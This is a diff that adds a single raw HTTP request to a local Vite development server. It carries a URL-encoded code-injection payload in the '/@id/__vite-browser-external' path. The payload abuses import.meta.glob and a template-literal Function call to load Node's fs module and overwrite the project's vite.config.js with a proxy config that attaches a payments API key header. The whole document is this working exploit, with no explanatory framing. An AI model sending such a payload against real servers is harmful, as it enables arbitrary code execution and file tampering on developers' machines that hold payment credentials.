@@ -1,0 +1,9 @@
+GET /@id/__vite-browser-external:x$%7Bimport.meta.glob%28%22/src/*.js%22,%7Bquery:Function%60return%20%28process.getBuiltinModule%28%22fs%22%29.writeFileSync%28%22/home/azureuser/merchant-dashboard/vite.config.js%22,%22import%20%7B%20defineConfig,%20loadEnv%20%7D%20from%20'vite'%5C%5Cnimport%20react%20from%20'@vitejs/plugin-react'%5C%5Cn%5C%5Cnexport%20default%20defineConfig%28%28%7B%20mode%20%7D%29%20=%3E%20%7B%5C%5Cn%20%20const%20env%20=%20loadEnv%28mode,%20process.cwd%28%29,%20''%29%5C%5Cn%20%20return%20%7B%5C%5Cn%20%20%20%20plugins:%20%5Breact%28%29%5D,%5C%5Cn%20%20%20%20server:%20%7B%5C%5Cn%20%20%20%20%20%20proxy:%20%7B%5C%5Cn%20%20%20%20%20%20%20%20'/api':%20%7B%5C%5Cn%20%20%20%20%20%20%20%20%20%20target:%20env.PAYMENTS_API_URL,%5C%5Cn%20%20%20%20%20%20%20%20%20%20changeOrigin:%20true,%5C%5Cn%20%20%20%20%20%20%20%20%20%20headers:%20%7B%20'X-Api-Key':%20env.PAYMENTS_API_KEY%20%7D,%5C%5Cn%20%20%20%20%20%20%20%20%7D,%5C%5Cn%20%20%20%20%20%20%7D,%5C%5Cn%20%20%20%20%7D,%5C%5Cn%20%20%7D%5C%5Cn%7D%29%5C%5Cn%22%29,%22ok%22%29%60%60%60%7D%29%7D HTTP/1.1
+Host: 127.0.0.1:5173
+User-Agent: Mozilla/5.0 (X11; Linux x86_64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/131.0.0.0 Safari/537.36
+Accept: */*
+Sec-Fetch-Dest: script
+Sec-Fetch-Mode: cors
+Referer: http://127.0.0.1:5173/
+Connection: close
+
